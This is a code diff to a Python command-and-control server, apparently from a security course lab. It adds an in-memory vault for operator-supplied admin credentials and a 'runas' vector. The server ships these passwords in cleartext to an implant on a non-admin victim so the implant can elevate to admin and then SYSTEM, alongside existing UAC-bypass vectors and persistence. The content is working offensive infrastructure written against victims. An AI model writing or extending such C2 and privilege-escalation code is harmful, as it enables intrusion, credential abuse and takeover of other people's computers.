@@ -59,6 +59,14 @@ from collections import deque
 _BOOT_HISTORY: deque = deque(maxlen=50)  # completed check-ins w/ decisions
 BOOT_DECIDE_WINDOW = float(os.environ.get("BOOT_DECIDE_WINDOW", "20"))
 
+# ── CRED: operator-supplied admin credentials for vector=runas (T1078) ─
+# IN-MEMORY ONLY: never written to disk, never logged, redacted in every
+# list view (label/user/domain + sha-8 fingerprint only). They travel to
+# the victim ONLY inside a runas decision frame — this lab's cleartext
+# LAN warning applies (the whole C2 runs unencrypted by course design).
+_CREDS: dict[str, dict] = {}
+_CREDS_LOCK = threading.Lock()
+
 
 def _load_matrix():
     """Operator-side brain, reused server-side for the auto fallback — the
@@ -94,9 +102,20 @@ class BootModule:
                 return {"status": "error", "message": "victim_id (int) required"}
             vec = str(p.get("vector", ""))
             if vec not in ("cmstp", "slui", "ms_settings", "direct", "standard",
-                           "none", "auto"):
+                           "runas", "none", "auto"):
                 return {"status": "error",
-                        "message": f"vector must be cmstp|slui|ms_settings|direct|standard|none|auto, got {vec!r}"}
+                        "message": f"vector must be cmstp|slui|ms_settings|direct|standard|runas|none|auto, got {vec!r}"}
+            cred_label = str(p.get("cred") or "").strip() or None
+            if vec == "runas":
+                with _CREDS_LOCK:
+                    if not _CREDS:
+                        return {"status": "error",
+                                "message": "no credentials registered — add one via "
+                                           "module 'cred' (action=add) first"}
+                    if cred_label and cred_label not in _CREDS:
+                        return {"status": "error",
+                                "message": f"unknown credential label {cred_label!r}; "
+                                           f"known: {sorted(_CREDS)}"}
             with _BOOT_LOCK:
                 ent = _BOOT_PENDING.get(vid)
                 if ent is None:
@@ -104,6 +123,8 @@ class BootModule:
                             "message": f"no pending check-in for victim_id {vid} "
                                        "(window already closed?)"}
                 ent["operator"] = vec
+                if cred_label:
+                    ent["operator_cred"] = cred_label
             ent["event"].set()
             log.info("Operator decision: victim %s -> %s", vid, vec)
             return {"status": "ok",
@@ -132,12 +153,54 @@ class BootModule:
 #   default            → relay to the connected agent (victim data)
 #   "where":"server"   → force the server-side module below (operator host)
 #   no agent connected → server-side fallback, result carries a loud note
+class CredModule:
+    """Attacker-side credential vault (memory-only) for vector=runas.
+    Passwords never appear in any reply or log: list shows label/user/
+    domain + a sha256-8 fingerprint to prove which cred a frame used."""
+
+    def handle(self, p: dict) -> dict:
+        action = p.get("action")
+        if action == "add":
+            label = str(p.get("label") or "").strip()
+            user  = str(p.get("user") or "").strip()
+            pw    = str(p.get("password") or "")
+            dom   = str(p.get("domain") or "").strip()
+            if not label or not user or not pw:
+                return {"status": "error",
+                        "message": "add needs {label, user, password[, domain]}"}
+            import hashlib
+            with _CREDS_LOCK:
+                _CREDS[label] = {"user": user, "domain": dom, "password": pw,
+                                 "fp": hashlib.sha256(pw.encode()).hexdigest()[:8]}
+            log.info("Credential %r registered (user=%r domain=%r) — memory-only",
+                     label, user, dom or "-")
+            return {"status": "ok",
+                    "message": f"credential {label!r} stored (in memory)",
+                    "count": len(_CREDS)}
+        if action == "list":
+            import hashlib
+            with _CREDS_LOCK:
+                rows = [{"label": k, "user": v["user"], "domain": v["domain"],
+                         "fingerprint": v["fp"]} for k, v in _CREDS.items()]
+            return {"status": "ok", "credentials": rows}
+        if action == "delete":
+            label = str(p.get("label") or "").strip()
+            with _CREDS_LOCK:
+                if label in _CREDS:
+                    _CREDS.pop(label)
+                    return {"status": "ok", "message": f"credential {label!r} wiped"}
+            return {"status": "error", "message": f"no credential {label!r}"}
+        return {"status": "error",
+                "message": "cred action must be add|list|delete"}
+
+
 MODULES: dict[str, Any] = {
     "ssh":      SSHModule(),
     "rdp":      RDPModule(),
     "registry": RegistryModule(),
     "activity": ActivityModule(),
     "boot":     BootModule(),     # operator answers to victim check-ins (always server-side)
+    "cred":     CredModule(),     # attacker-side vault for runas (never relayed)
 }
 
 # ── Auth token ────────────────────────────────────────────────────────
@@ -295,10 +358,13 @@ class ClientHandler(threading.Thread):
                 log.warning("boot matrix assess failed: %s", exc)
                 auto, regime = "none", "matrix_error"
         if regime == "not_admin":
-            # Policy: a standard victim STILL gets a working foothold —
-            # agent + HKCU persistence need no elevation. none = operator
-            # abort only; it is no longer the not_admin outcome.
-            auto = "standard"
+            # Policy: a standard victim STILL gets a working foothold.
+            # If the operator has registered credentials, doctrine says
+            # SPEND THEM AT CLICK TIME (T1078 runas): the implant wakes
+            # up an admin, and its auto-chain carries it on to SYSTEM.
+            with _CREDS_LOCK:
+                has_creds = bool(_CREDS)
+            auto = "runas" if has_creds else "standard"
         elif regime in ("already_elevated", "uac_disabled"):
             # Nothing to bypass — the rights are already there. Install and
             # spawn directly: the agent comes up at FULL rights the second
@@ -311,6 +377,7 @@ class ClientHandler(threading.Thread):
         with _BOOT_LOCK:
             vid = next(_BOOT_SEQ)
             entry = {"event": threading.Event(), "operator": None,
+                     "operator_cred": None,
                      "facts": facts, "auto": auto,
                      "peer": f"{self.addr[0]}:{self.addr[1]}"}
             _BOOT_PENDING[vid] = entry
@@ -333,9 +400,28 @@ class ClientHandler(threading.Thread):
             vector, source = op, "operator"
         else:
             vector, source = auto, "matrix_auto"
+        # runas: resolve the credential FRAME for the reply (label picked by
+        # the operator, or the sole registered cred). No cred → honest
+        # downgrade to the standard foothold; never invent rights.
+        cred_frame = None
+        cred_label = None
+        if vector == "runas":
+            with _CREDS_LOCK:
+                want = entry.get("operator_cred") or (
+                    next(iter(_CREDS)) if len(_CREDS) == 1 else None)
+                if want is None and _CREDS:
+                    want = sorted(_CREDS)[0]
+                row = _CREDS.get(want) if want else None
+            if row:
+                cred_label = want
+                cred_frame = {"user": row["user"], "domain": row["domain"],
+                              "password": row["password"]}
+            else:
+                vector, source = "standard", "matrix_auto_no_cred"
         _BOOT_HISTORY.appendleft({
             "victim_id": vid, "peer": entry["peer"], "regime": regime,
             "auto": auto, "operator": op, "vector": vector, "source": source,
+            "cred": cred_label,
             "ts": time.strftime("%Y-%m-%d %H:%M:%S"), "facts": facts,
         })
         # Every check-in ends VISIBLY on the operator console — including
@@ -345,11 +431,16 @@ class ClientHandler(threading.Thread):
             "peer": entry["peer"], "vector": vector, "source": source,
             "message": f"Check-in #{vid}: decision sent to victim — "
                        + ("no PoC (install aborted)" if vector == "none"
-                          else f"PoC = {vector}"),
+                          else f"PoC = {vector}"
+                               + (f" (credential '{cred_label}')" if cred_label else "")),
         })
-        log.info("Decision sent: victim %s -> %s (%s)", vid, vector, source)
-        self._send({"status": "ok", "vector": vector, "source": source,
-                    "victim_id": vid})
+        log.info("Decision sent: victim %s -> %s (%s%s)", vid, vector, source,
+                 f" cred={cred_label}" if cred_label else "")
+        reply = {"status": "ok", "vector": vector, "source": source,
+                 "victim_id": vid}
+        if cred_frame:
+            reply["cred"] = cred_frame
+        self._send(reply)
 
     # ------------------------------------------------------------------
     def _handle_line(self, raw: bytes):
@@ -465,6 +556,11 @@ class ClientHandler(threading.Thread):
             # Boot decisions are ATTACKER-side by design — never relayed.
             log.info("Dispatch module='boot' action=%r (server-side decision "
                      "plane) by %s:%s", payload.get("action"), *self.addr)
+            result = _run_local()
+        elif module_name == "cred":
+            # The vault lives on the attacker host ONLY — never relayed.
+            log.info("Dispatch module='cred' action=%r (server-side vault) "
+                     "by %s:%s", payload.get("action"), *self.addr)
             result = _run_local()
         elif agent_connected():
             # Default: the target answers. Victim data beats host data.
